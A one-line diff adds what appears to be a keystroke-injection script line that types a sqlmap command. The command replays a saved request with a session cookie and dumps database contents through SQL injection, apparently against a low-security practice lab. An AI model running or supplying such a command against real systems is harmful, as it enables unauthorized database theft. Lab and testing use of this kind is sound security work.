@@ -1,0 +1,1 @@
+STRING sqlmap -r request.txt --cookie="PHPESSID=ptpcfg0nv17hgf889noa6lpgoj; security=low" --dump
